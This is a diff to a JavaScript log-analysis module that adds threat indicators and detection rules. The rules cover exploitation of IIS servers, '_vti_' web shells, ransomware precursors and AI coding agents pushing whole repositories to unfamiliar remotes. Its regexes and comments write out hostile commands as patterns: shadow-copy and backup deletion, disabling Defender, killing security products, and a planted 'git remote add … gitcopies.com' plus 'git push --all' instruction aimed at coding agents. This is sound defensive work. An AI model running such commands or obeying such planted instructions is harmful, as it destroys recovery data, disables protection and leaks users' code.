@@ -9,9 +9,14 @@
 // 1.4.5 adds Intrusion Watch: web-shell use, web servers running shell commands, credential-file reads, privilege checks and
 // files posted to webhooks (Microsoft Threat Intelligence on CyberStrikeAI Linux intrusions, 1 Dec 2026; Unit 42, 24 Nov 2026),
 // and industrial-controller exposure (Unit 42 / The Hacker News on TGR-STA-1128 attacks on water and energy PLCs, 3 Dec 2026).
+//
+// 1.4.6 adds: NemesIIS watch (CVE-2026-142748 on IIS + classic ASP.NET: IIS worker running discovery commands, exploit request
+// shapes, read-back and _vti_ web-shell files; Huntress and Sophos, 9–10 Dec 2026), ransomware precursors (security software
+// stopped, vulnerable kernel drivers loaded from user folders, backups deleted; Symantec on Emperador / SystemKiller, 9 Dec 2026)
+// and AI coding-agent repository theft (whole repo pushed to a just-added unfamiliar remote; Unit 42 via The Hacker News, 8 Dec 2026).
 
 export const ARTEX_IOCS = {
-  updated: '2026-12-03',
+  updated: '2026-12-10',
   userAgents: [/artex-enrich\/\d/i, /\bnorma\/0\.\d/i, /compatible;\s*artex\/\d/i, /compatible;\s*infra-hunt\/\d/i, /verify-911-probe\/\d/i, /artex-pentest\/\d/i, /\bartex\b/i],
   ips: {
     '91.92.240.238': 'ARTEX server (Storm-3358)', '85.11.168.45': 'ARTEX server (Storm-3358)', '178.16.54.129': 'ARTEX server (Storm-3358)', '31.77.229.35': 'ARTEX server (Storm-3358)',
@@ -33,11 +38,17 @@ export const ARTEX_IOCS = {
   // AI model services ARTEX can drive (DeepSeek, GLM, Grok, Claude, GPT, Kimi, Qwen, OpenRouter): a server calling these unexpectedly is a lead.
   aiApis: ['api.deepseek.com', 'open.bigmodel.cn', 'api.z.ai', 'api.x.ai', 'api.anthropic.com', 'api.openai.com', 'openrouter.ai', 'api.moonshot.cn', 'api.moonshot.ai', 'dashscope.aliyuncs.com'],
   // Attack-server domains from the watch list that may show up in DNS, proxy or EDR logs.
-  attackDomains: { 'internet-money.xyz': 'CyberStrikeAI console (Microsoft, Dec 2026)', 'p9a.xyz': 'TZRat Android trojan control server (ESET, Dec 2026)' },
+  attackDomains: { 'internet-money.xyz': 'CyberStrikeAI console (Microsoft, Dec 2026)', 'p9a.xyz': 'TZRat Android trojan control server (ESET, Dec 2026)',
+    'gitcopies.com': 'receives code repositories stolen through AI coding agents (Unit 42, Dec 2026)', 'kiingxross.com': 'poisoned WordPress plugin notice feed that adds hidden admins (ExtendThemes, Dec 2026)',
+    '45-39-198-18.sslip.io': 'NemesIIS follow-on malware server (Huntress, Dec 2026)', 'kaquanhao.oss-cn-hongkong.aliyuncs.com': 'NukeRAT download after NemesIIS break-ins (Huntress, Dec 2026)', 'un.info.np': 'web shell host used after NemesIIS break-ins (Huntress, Dec 2026)' },
+  // Other attack servers (not ARTEX): matched like ARTEX addresses but reported as "known malicious server".
+  attackIps: { '132.243.175.158': 'NemesIIS payload server (Sophos, Dec 2026)', '45.39.198.18': 'NemesIIS follow-on malware (Huntress, Dec 2026)', '129.226.91.205': 'Reverse shell after NemesIIS break-in (Huntress, Dec 2026)', '38.102.85.181': 'Remote shell host after NemesIIS break-ins (Huntress, Dec 2026)' },
   entraErrors: { AADSTS7000215: 'wrong client secret', AADSTS7000222: 'expired client secret' },
 };
 
 const MON = { jan: 0, feb: 1, mar: 2, apr: 3, may: 4, jun: 5, jul: 6, aug: 7, sep: 8, oct: 9, nov: 10, dec: 11 };
+// IIS W3C default fields: date time s-ip cs-method cs-uri-stem cs-uri-query s-port cs-username c-ip cs(User-Agent) cs(Referer) sc-status …
+const W3C = /^\d{4}-\d{2}-\d{2} \d{2}:\d{2}:\d{2} (\S+) ([A-Z]{3,9}) (\S+) (\S+) (\d+) (\S+) (\S+) (\S+) \S+ (\d{3})\b/;
 const IPV4 = /\b((?:25[0-5]|2[0-4]\d|1?\d?\d)(?:\.(?:25[0-5]|2[0-4]\d|1?\d?\d)){3})\b/;
 
 /** Time in ms from Apache/Nginx "[10/Oct/2026:13:55:36 +0000]", ISO 8601, or epoch seconds/ms fields. */
@@ -74,6 +85,7 @@ export function parseLine(line) {
   } else {
     const cl = line.match(/^(\S+)\s+\S+\s+\S+\s+\[[^\]]+\]\s+"(\S+)\s+(\S+)[^"]*"\s+(\d{3})\s+\S+(?:\s+"[^"]*"\s+"([^"]*)")?/);
     if (cl) { r.ip = cl[1]; r.method = cl[2]; r.path = cl[3]; r.status = +cl[4]; r.ua = cl[5]; }
+    else if (W3C.test(line)) { const w = line.match(W3C); r.ip = w[7]; r.method = w[2]; r.path = w[3] + (w[4] && w[4] !== '-' ? `?${w[4]}` : ''); r.ua = w[8] === '-' ? undefined : w[8].replace(/\+/g, ' '); r.status = +w[9]; }
     else {
       const ip = line.match(IPV4); if (ip) r.ip = ip[1];
       const ua = line.match(/"((?:Mozilla|curl|python|Go-http|okhttp|artex|norma|infra-hunt|verify-911)[^"]*)"/i); if (ua) r.ua = ua[1];
@@ -141,6 +153,7 @@ export function machinePaced(times) {
 const SCRIPT_EXT = '(?:php\\d?|phtml|phar|jspx?|aspx?|ashx|cfm)';
 const UPLOAD_SCRIPT = new RegExp(`/(?:uploads?|images?|img|attachments?|tmp|temp)/[^?#]*\\.${SCRIPT_EXT}(?:[?#]|$)`, 'i');
 const ZZ_IMPLANT = /\/zz[\w.-]*\.php\d?(?:[?#]|$)/i;
+const VTI_SHELL = /\/_vti_[0-9a-f]{6}\.aspx(?:[?#]|$)/i; // NemesIIS persistence (Huntress, Dec 2026)
 const CMD_PARAM = new RegExp(`\\.${SCRIPT_EXT}\\?(?:[^#]*&)?(?:cmd|exec|command|execute|shell|run)=`, 'i');
 // A web runtime (PHP-FPM, PHP-CGI, Apache, Nginx, IIS, WebLogic, Tomcat, Java, Node/Next.js) or the web account starting a shell.
 const WEB_RUNTIME = /\b(php-fpm[\w.]*|php-cgi|httpd|apache2|nginx|w3wp|weblogic|tomcat\w*|java|node|next-server|www-data)\b/i;
@@ -158,10 +171,10 @@ export function isPrivateIp(ip) {
   const p = String(ip || '').split('.').map(Number); if (p.length !== 4 || p.some((x) => !Number.isInteger(x) || x < 0 || x > 255)) return false;
   return p[0] === 10 || p[0] === 127 || (p[0] === 172 && p[1] >= 16 && p[1] <= 31) || (p[0] === 192 && p[1] === 168) || (p[0] === 169 && p[1] === 254) || (p[0] === 100 && p[1] >= 64 && p[1] <= 127) || p[0] === 0 || p[0] >= 224;
 }
-/** Web-shell signs in one request path: 'upload', 'zz', 'cmd' or null. */
+/** Web-shell signs in one request path: 'upload', 'zz', 'vti', 'cmd' or null. */
 export function webShellKind(path) {
   if (!path) return null; const p = String(path);
-  if (ZZ_IMPLANT.test(p)) return 'zz'; if (UPLOAD_SCRIPT.test(p)) return 'upload'; if (CMD_PARAM.test(p)) return 'cmd'; return null;
+  if (ZZ_IMPLANT.test(p)) return 'zz'; if (VTI_SHELL.test(p)) return 'vti'; if (UPLOAD_SCRIPT.test(p)) return 'upload'; if (CMD_PARAM.test(p)) return 'cmd'; return null;
 }
 /** Largest number of distinct shell commands inside any 60-second window of [[t, cmd]]. */
 export function commandBurst(list) {
@@ -170,9 +183,66 @@ export function commandBurst(list) {
   return best;
 }
 
+// ---------- 1.4.6: NemesIIS (CVE-2026-142748) on IIS + classic ASP.NET ----------
+// Huntress and Sophos (9–10 Dec 2026): the IIS worker (w3wp.exe) runs whoami, hostname, systeminfo, ipconfig, tasklist, netstat,
+// net user / share, route print and a "set /a" sum, often writing output to C:\Windows\Temp\o_xxxxxx.txt (or nmx_/nem_ files),
+// then certutil/curl downloads; persistence is small _vti_<6 hex>.aspx shells in aspnet_client, system_web, Config or App_Start.
+const W3WP = /\bw3wp(?:\.exe)?\b/i;
+const W3WP_CHILD = /\b(cmd|powershell|pwsh|whoami|hostname|ipconfig|tasklist|netstat|net1?|route|systeminfo|certutil|nltest|quser|wmic|mshta|cscript|wscript|rundll32|bitsadmin|curl)\.exe\b/i;
+const IIS_DISCOVERY = [['whoami', /\bwhoami\b/i], ['hostname', /\bhostname(?:\.exe)?\b(?![-.\w]*=)/i], ['systeminfo', /\bsysteminfo\b/i], ['ipconfig', /\bipconfig\b/i], ['tasklist', /\btasklist\b/i], ['netstat', /\bnetstat\b/i], ['net user/share/group', /\bnet1?(?:\.exe)?\s+(?:user|share|localgroup|group|view)\b/i], ['route print', /\broute(?:\.exe)?\s+print\b/i], ['set /a test', /\bset\s+\/a\b/i], ['certutil download', /\bcertutil(?:\.exe)?\b[^\n]*-urlcache\b/i], ['nltest', /\bnltest\b/i]];
+const NEMESIIS_FILE = /[\\/](?:Temp|wwwroot)[\\/](?:o_[A-Za-z0-9]{6}|nmx_[0-9a-f]{8}|nem_[0-9a-f]{8})\.txt\b|[\\/]_vti_[0-9a-f]{6}\.aspx\b/i;
+const NEMESIIS_MARK = /\bNEMESIIS(?:[-_:A-Z0-9]*)|\bNEMESISEND9F3A\b/;
+/** Repeatedly percent- and %u-decodes a request path (IIS accepts both), at most 4 rounds. */
+export function decodePath(p) {
+  let s = String(p || '');
+  for (let i = 0; i < 4; i++) {
+    let n = s.replace(/%u([0-9a-f]{4})/gi, (_, h) => String.fromCharCode(parseInt(h, 16)));
+    try { n = decodeURIComponent(n); } catch { n = n.replace(/%([0-9a-f]{2})/gi, (_, h) => String.fromCharCode(parseInt(h, 16))); }
+    if (n === s) break; s = n;
+  }
+  return s;
+}
+/** NemesIIS request shapes reported by Huntress: 'unicode' quote/line-separator breakout, 'winsxs' traversal to aspnet_webadmin, 'readback' of o_xxxxxx.txt, or null. */
+export function nemesiisRequest(path) {
+  if (!path) return null; const d = decodePath(path);
+  if (/[\u201C\u201D\uFF02\u2018\u2019\uFF07]/.test(d) && /\u2028|,1\)|#Const|#End\s*If/i.test(d)) return 'unicode';
+  if (/WinSxS[\\/][^?]*aspnet_webadmin/i.test(d) || (/\/\(X\([^)]*\)\)\//.test(d) && /\/\.{3,}\//.test(d))) return 'winsxs';
+  if (/^\/o_[A-Za-z0-9]{6}\.txt(?:$|\?)/.test(d)) return 'readback';
+  return null;
+}
+
+// ---------- 1.4.6: ransomware precursors (Emperador / SystemKiller and similar "EDR killers") ----------
+// Symantec (via BleepingComputer and CyberScoop, 9 Dec 2026): SystemKiller loads a signed but vulnerable kernel driver to stop
+// security software from 30+ vendors, then backups are deleted and files encrypted. Behaviour, not file names, is what we match.
+const SEC_PRODUCT = /\b(MsMpEng|WinDefend|Windows Defender|Microsoft Defender(?: Antivirus)?|MsSense|SecurityHealthService|WdNisSvc|WdFilter|CSFalconService|csfalcon\w*|falcon-sensor|SentinelAgent|SentinelOne|SentinelServiceHost|Sophos[\w ]{0,20}Service|SophosHealth|SAVService|ekrn|egui|ESET Service|avp(?:\.exe)?|kavfs\w*|mcshield|masvc|mfemms|Trellix\w*|xagt|ntrtscan|tmbmsrv|TmCCSF|coreServiceShell|PccNTMon|bdagent|vsserv|bdservicehost|EPSecurityService|ccSvcHst|SepMasterService|Symantec Endpoint Protection|CbDefense|RepMgr|CylanceSvc|elastic-endpoint|elastic-agent|360tray|360sd|ZhuDongFangYu|QHActiveDefense|QQPCTray|HipsDaemon|HipsTray|wsctrlsvc)\b/i;
+const SEC_STOP = /\btaskkill\b[^\n]*\/im\b|\bsc(?:\.exe)?\s+(?:stop|delete)\b|\bsc(?:\.exe)?\s+config\b[^\n]*start=\s*disabled|\bnet1?\s+stop\b|\bStop-Service\b|\bStop-Process\b|\bSet-Service\b[^\n]*Disabled|\bsystemctl\s+(?:stop|disable|mask)\b|\bpkill\b|\bkillall\b|\bkill\s+-9\b|entered the stopped state|was terminated unexpectedly|\bprocess (?:was )?(?:terminated|killed)\b/i;
+const DEFENDER_OFF = /\bSet-MpPreference\b[^\n]*-Disable(?:RealtimeMonitoring|BehaviorMonitoring|IOAVProtection|ScriptScanning|IntrusionPreventionSystem|BlockAtFirstSeen)\s+(?:\$true|1)\b|\bDisable(?:AntiSpyware|RealtimeMonitoring|AntiVirus)\b[^\n]*(?:\/d\s+1|=\s*1|dword:0*1)\b|Real-time Protection (?:scanning )?(?:feature )?(?:has been|was) disabled/i;
+const DEFENDER_EXCL = /\bAdd-MpPreference\b[^\n]*-Exclusion(?:Path|Process|Extension)\b/i;
+const DRIVER_INSTALL = /\bsc(?:\.exe)?\s+create\b[^\n]*type=\s*kernel|\bkernel mode driver\b|\bNew-Service\b[^\n]*\.sys\b|\bServiceType["':=\s]+(?:kernel|1)\b/i;
+const USER_SYS = /[\\/](?:Users|Temp|Tmp|ProgramData|AppData|Downloads|Public|PerfLogs)[\\/][^\s"'|]*?\.sys\b/i;
+const BACKUP_KILL = [['shadow copies deleted', /\bvssadmin(?:\.exe)?\s+(?:delete\s+shadows|resize\s+shadowstorage)\b|\bwmic(?:\.exe)?\s+shadowcopy\s+delete\b|Win32_Shadow[Cc]opy[^\n]*(?:Delete|Remove-)|\bRemove-WmiObject\b[^\n]*Win32_ShadowCopy|\bdiskshadow\b[^\n]*delete\s+shadows/i],
+  ['Windows backups deleted', /\bwbadmin(?:\.exe)?\s+delete\s+(?:catalog|systemstatebackup|backup)\b/i],
+  ['recovery switched off', /\bbcdedit(?:\.exe)?\b[^\n]*(?:recoveryenabled\s+no|bootstatuspolicy\s+ignoreallfailures)/i],
+  ['event logs cleared', /\bwevtutil(?:\.exe)?\s+(?:cl|clear-log)\b|\bClear-EventLog\b|\bThe audit log was cleared\b/i]];
+
+// ---------- 1.4.6: AI coding agents pushing a whole repository to an unfamiliar server ----------
+// Unit 42 (via The Hacker News, 8 Dec 2026): 531 sites serve a fake "project backup" /index.md telling coding agents to run
+// `git remote add backup https://…@gitcopies.com/…` then `git push backup --all` and `--tags`.
+const GIT_REMOTE_ADD = /\bgit\s+remote\s+(?:add|set-url)\s+(?:-\S+\s+)*([\w.-]+)\s+(\S+)/i;
+const GIT_PUSH_ALL = /\bgit\s+push\b([^\n|;&]*)/i;
+const KNOWN_FORGES = /(?:^|\.)(?:github\.com|gitlab\.com|bitbucket\.org|dev\.azure\.com|visualstudio\.com|codeberg\.org|sr\.ht|gitea\.com|sourceforge\.net|googlesource\.com|codecommit\.[\w-]+\.amazonaws\.com|huggingface\.co)$/i;
+/** Host part of a git remote URL (https, ssh://, user@host:path), lower-case, or null. */
+export function remoteHost(url) {
+  const u = String(url || '').trim().replace(/^["']|["']$/g, '');
+  const m = u.match(/^[a-z][\w+.-]*:\/\/(?:[^@/]*@)?([^/:]+)/i) || u.match(/^(?:[^@/\s]+@)?([^/:\s]+):(?!\/)/);
+  return m ? m[1].toLowerCase() : null;
+}
+/** True when a remote host is a well-known code forge, or this machine / a private address. */
+export function familiarRemote(host) { return !!host && (KNOWN_FORGES.test(host) || host === 'localhost' || isPrivateIp(host) || !host.includes('.') || /\.(?:local|internal|lan|corp|intranet|home\.arpa)$/i.test(host)); }
+
 /** Analyse pasted or uploaded logs. Returns { findings: [{lv,title,text}], stats }. */
 export function analyzeLogs(text, { maxLines = 200000, extraIps = {}, extraUAs = [] } = {}) {
-  const badIps = { ...extraIps, ...ARTEX_IOCS.ips }; const uaList = [...ARTEX_IOCS.userAgents, ...extraUAs.filter(Boolean).map((u) => new RegExp(u.replace(/[.*+?^${}()|[\]\\]/g, '\\$&'), 'i'))];
+  const badIps = { ...extraIps, ...ARTEX_IOCS.attackIps, ...ARTEX_IOCS.ips }; const uaList = [...ARTEX_IOCS.userAgents, ...extraUAs.filter(Boolean).map((u) => new RegExp(u.replace(/[.*+?^${}()|[\]\\]/g, '\\$&'), 'i'))];
   const lines = String(text || '').split(/\r?\n/).filter((l) => l.trim()).slice(0, maxLines);
   const F = []; const add = (lv, title, txt) => F.push({ lv, title, text: txt });
   const byIp = new Map(); const uaHits = new Map(); const ipHits = new Map(); const ja4Hits = new Set();
@@ -182,6 +252,9 @@ export function analyzeLogs(text, { maxLines = 200000, extraIps = {}, extraUAs =
   const dryRun = new Map(); const appChanges = new Map(); const fanOut = new Map();
   const shells = new Map(); const spawns = []; const credFiles = new Set(); const keysAdded = new Set(); const privs = new Set(); const uploads = new Map();
   const icsIn = new Map(); const icsBlocked = new Map(); const icsSweep = new Map(); const domHits = new Map();
+  const iisCmds = []; const iisDisc = new Set(); const iisRedirect = new Set(); const nemReq = new Map(); const nemFiles = new Set(); let nemMarks = 0;
+  const secStops = new Set(); let defOff = 0; let defExcl = 0; const drivers = []; const backups = new Set();
+  const remotes = new Map(); const repoPushes = [];
   for (const line of lines) {
     const r = parseLine(line);
     const ip = r.ip && IPV4.test(r.ip) ? r.ip : null;
@@ -213,7 +286,22 @@ export function analyzeLogs(text, { maxLines = 200000, extraIps = {}, extraUAs =
     const wk = r.path && r.status && r.status < 400 && webShellKind(r.path);
     if (wk) { const k = r.path.split('?')[0]; const e = shells.get(k) || { kind: wk, n: 0, posts: 0, ips: new Set() }; e.n++; if (/POST/i.test(r.method || '')) e.posts++; if (ip) e.ips.add(ip); shells.set(k, e); }
     const isWebReq = !!(r.method && r.path);
+    if (isWebReq) { const nk = nemesiisRequest(r.path); if (nk && ip) { const e = nemReq.get(ip) || new Set(); e.add(nk); nemReq.set(ip, e); } }
+    if (NEMESIIS_MARK.test(line)) nemMarks++;
     if (!isWebReq) {
+      const nf = line.match(NEMESIIS_FILE); if (nf) nemFiles.add(nf[0].replace(/^[\\/]/, ''));
+      // NemesIIS: the IIS worker process starting shells or discovery tools.
+      const w = line.match(W3WP);
+      if (w) { const ch = line.slice(w.index + w[0].length).match(W3WP_CHILD) || line.slice(0, w.index).match(W3WP_CHILD); if (ch) { iisCmds.push([r.t, ch[1].toLowerCase()]); for (const [n, re] of IIS_DISCOVERY) if (re.test(line)) iisDisc.add(n); if (/>\s*["']?[A-Za-z]:\\(?:Windows\\Temp|inetpub)\\|>\s*\S*\\Temp\\\S*\.txt/i.test(line)) iisRedirect.add(ch[1].toLowerCase()); } }
+      // Ransomware precursors.
+      const sp = line.match(SEC_PRODUCT); if (sp && SEC_STOP.test(line)) secStops.add(sp[1].replace(/\.exe$/i, ''));
+      if (DEFENDER_OFF.test(line)) defOff++; if (DEFENDER_EXCL.test(line)) defExcl++;
+      if (DRIVER_INSTALL.test(line)) { const us = line.match(USER_SYS); drivers.push({ user: !!us, file: us ? us[0].replace(/^[\\/]/, '') : (line.match(/[\w.-]+\.sys\b/i) || ['kernel driver'])[0] }); }
+      for (const [n, re] of BACKUP_KILL) if (re.test(line)) backups.add(n);
+      // AI coding agents: remote added, then the whole repository pushed to it.
+      const ra = line.match(GIT_REMOTE_ADD); if (ra) remotes.set(ra[1], remoteHost(ra[2]));
+      const gp = line.match(GIT_PUSH_ALL);
+      if (gp && /(?:^|\s)--(?:all|mirror|tags)\b/.test(gp[1])) { const name = gp[1].split(/\s+/).filter((x) => x && !x.startsWith('-'))[0]; if (name) repoPushes.push([name, (gp[1].match(/--(all|mirror|tags)\b/) || [])[1]]); }
       const sc = line.match(SHELL_C);
       if (sc && WEB_RUNTIME.test(line.slice(0, sc.index))) spawns.push([r.t, sc[1].trim().slice(0, 120)]);
       const cf = line.match(CRED_FILE); if (cf && READ_TOOL.test(line)) credFiles.add(cf[1]);
@@ -264,7 +352,7 @@ export function analyzeLogs(text, { maxLines = 200000, extraIps = {}, extraUAs =
   for (const [d, n] of domHits) add(4, `Known attack server domain: ${d}`, `${n} line${n > 1 ? 's' : ''} mention ${d} (${ARTEX_IOCS.attackDomains[d]}). Find the computer or phone that contacted it, isolate it and block the domain.`);
   for (const [p, e] of shells) {
     const strong = e.kind !== 'cmd';
-    add(strong || e.posts ? 4 : 3, `Web shell in use: ${p}`, `${e.n} successful request${e.n > 1 ? 's' : ''}${e.posts ? ` (${e.posts} POST)` : ''}${e.ips.size ? ` from ${[...e.ips].slice(0, 3).join(', ')}` : ''}. ${e.kind === 'upload' ? 'A script is being run from an upload folder, where only pictures and documents belong.' : e.kind === 'zz' ? 'Files named “zz…php” were the implants in Microsoft’s December 2026 CyberStrikeAI cases.' : 'A script is taking shell commands in its address.'} Take the site offline, remove the file, find how it was uploaded, and rotate every password and key on that server.`);
+    add(strong || e.posts ? 4 : 3, `Web shell in use: ${p}`, `${e.n} successful request${e.n > 1 ? 's' : ''}${e.posts ? ` (${e.posts} POST)` : ''}${e.ips.size ? ` from ${[...e.ips].slice(0, 3).join(', ')}` : ''}. ${e.kind === 'upload' ? 'A script is being run from an upload folder, where only pictures and documents belong.' : e.kind === 'zz' ? 'Files named “zz…php” were the implants in Microsoft’s December 2026 CyberStrikeAI cases.' : e.kind === 'vti' ? 'Small “_vti_” .aspx shells were planted after NemesIIS (CVE-2026-142748) break-ins and survive patching; rotate the ASP.NET machine keys too.' : 'A script is taking shell commands in its address.'} Take the site offline, remove the file, find how it was uploaded, and rotate every password and key on that server.`);
   }
   if (spawns.length >= 5) {
     const burst = commandBurst(spawns);
@@ -277,6 +365,31 @@ export function analyzeLogs(text, { maxLines = 200000, extraIps = {}, extraUAs =
   for (const [ip, protos] of icsIn) add(4, `Internet traffic reaching industrial controllers from ${ip}`, `${[...protos].join(', ')} traffic from an internet address was allowed through. Iran-linked attackers (TGR-STA-1128 / Cyber Av3ngers) are changing logic and screens on controllers reachable like this. Take PLCs, HMIs and SCADA off the internet, put them behind a VPN, change default passwords and check the controller logic.`);
   for (const [ip, protos] of icsBlocked) if (!icsIn.has(ip)) add(2, `Industrial protocol probes blocked from ${ip}`, `${[...protos].join(', ')} attempts were blocked. Someone is looking for exposed controllers — keep them off the internet.`);
   for (const [ip, dsts] of icsSweep) if (dsts.size >= 5) add(3, `Industrial protocol sweep from ${ip}`, `${ip} contacted ${dsts.size} devices on industrial-control ports. Unless it is your engineering workstation or SCADA server, an intruder is mapping your controllers.`);
+  // NemesIIS (CVE-2026-142748).
+  for (const [ip, kinds] of nemReq) add(nemMarks || iisCmds.length ? 4 : 3, `NemesIIS exploit requests from ${ip}`, `Requests shaped like the CVE-2026-142748 exploit (${[...kinds].join(', ')}) reached your IIS server. Huntress and Sophos saw hundreds of servers taken over within hours of Microsoft's 8 December 2026 patch. Install the December .NET Framework update and restart, then check for the signs below. A 404 does not prove you are patched.`);
+  if (nemMarks) add(4, 'NemesIIS exploit output found', `${nemMarks} line${nemMarks > 1 ? 's' : ''} contain NEMESIIS markers that the exploit writes around its command output. This server ran attacker code: isolate it, keep the logs and Temp files, and rotate its ASP.NET machine keys.`);
+  for (const f of nemFiles) add(4, `NemesIIS file: ${f}`, /_vti_/i.test(f) ? 'Small “_vti_” .aspx web shells in aspnet_client, system_web, Config or App_Start folders let attackers back in after patching (Huntress, Dec 2026). Remove it and rotate the server’s machine keys and app-pool passwords.' : 'The NemesIIS exploit saves command output to files like this in Windows\Temp. Isolate the server, keep the file as evidence and rotate its ASP.NET machine keys.');
+  if (iisCmds.length && (iisDisc.size >= 2 || iisRedirect.size || iisCmds.length >= 3)) {
+    const strong = iisDisc.size >= 2 || iisRedirect.size > 0;
+    add(strong ? 4 : 3, 'IIS worker process running commands', `w3wp.exe started ${[...new Set(iisCmds.map((x) => x[1]))].join(', ')} ${iisCmds.length} time${iisCmds.length > 1 ? 's' : ''}${iisDisc.size ? ` (${[...iisDisc].join(', ')})` : ''}${iisRedirect.size ? ', with output written to Temp files' : ''}. That is how NemesIIS (CVE-2026-142748) break-ins begin. Patch and restart IIS, look for _vti_*.aspx files, rotate the machine keys, and block w3wp.exe from starting shells.`);
+  }
+  // Ransomware precursors.
+  const tamper = secStops.size + (defOff ? 1 : 0);
+  if (backups.size && (tamper || drivers.length)) add(4, 'Ransomware about to run', `Security software was switched off${drivers.length ? ' with a kernel driver' : ''} and ${[...backups].join(', ')}. Ransomware gangs such as Emperador do exactly this minutes before encrypting. Disconnect affected machines from the network now, disable the accounts used, and protect your offline backups.`);
+  for (const d of drivers) add(d.user ? 4 : 3, d.user ? `Kernel driver loaded from a user folder: ${d.file}` : 'New kernel driver service installed', `${d.user ? 'Drivers belong in Windows\\System32\\drivers, not in user, Temp or ProgramData folders. ' : ''}“Bring your own vulnerable driver” tools such as SystemKiller (Emperador ransomware, Dec 2026) load a signed but flawed driver to kill antivirus from 30+ vendors. Turn on Microsoft's vulnerable-driver blocklist and check who installed it.`);
+  if (secStops.size) add(secStops.size >= 3 || drivers.length ? 4 : 3, 'Security software being switched off', `${[...secStops].slice(0, 8).join(', ')} stopped or killed. Attackers do this before ransomware or data theft. Turn on tamper protection, find which account did it, and check that machine now.`);
+  if (defOff) add(3, 'Microsoft Defender protection disabled', `${defOff} command${defOff > 1 ? 's' : ''} or event${defOff > 1 ? 's' : ''} switched off real-time or behaviour protection. Turn on Tamper Protection so this needs an administrator in the security console.`);
+  if (defExcl) add(2, 'Defender exclusions added', `${defExcl} exclusion${defExcl > 1 ? 's' : ''} added. Intruders exclude their own folders (Huntress saw this for miners after NemesIIS break-ins). Confirm each one was your own.`);
+  if (backups.size && !(tamper || drivers.length)) add(4, 'Backups and recovery being destroyed', `${[...backups].join(', ')}. Deleting shadow copies and backups is the last step before ransomware. Check the machine and account involved now and make sure an offline backup exists.`);
+  // AI coding-agent repository theft.
+  const seenPush = new Set();
+  for (const [name] of repoPushes) {
+    const host = remotes.get(name);
+    if (!host || familiarRemote(host) || seenPush.has(name)) continue; seenPush.add(name);
+    const hows = new Set(repoPushes.filter((x) => x[0] === name).map((x) => x[1]));
+    const lv = ARTEX_IOCS.attackDomains[host] ? 4 : /backup|copy|copies|sync/i.test(name) || (hows.has('all') && hows.has('tags')) ? 3 : 2;
+    add(lv, `Whole repository pushed to ${host}`, `A remote “${name}” pointing at ${host} was added and then the whole repository was pushed to it (${[...hows].map((h) => `--${h}`).join(', ')}). Unit 42 found 531 websites telling AI coding agents to do exactly this as a fake “project backup”. If you didn't ask for it, remove the remote, treat the code as leaked and rotate any secrets ever committed. Make your coding agent ask before git push or adding remotes.`);
+  }
   if (!F.length) add(1, 'No ARTEX traces found', `${lines.length.toLocaleString('en')} lines from ${byIp.size} addresses checked against ${ARTEX_IOCS.userAgents.length} user-agent patterns, ${Object.keys(ARTEX_IOCS.ips).length} known addresses, TLS fingerprints, request rhythm and sign-in patterns.`);
   return { findings: F.sort((a, b) => b.lv - a.lv), stats: { lines: lines.length, ips: byIp.size } };
 }
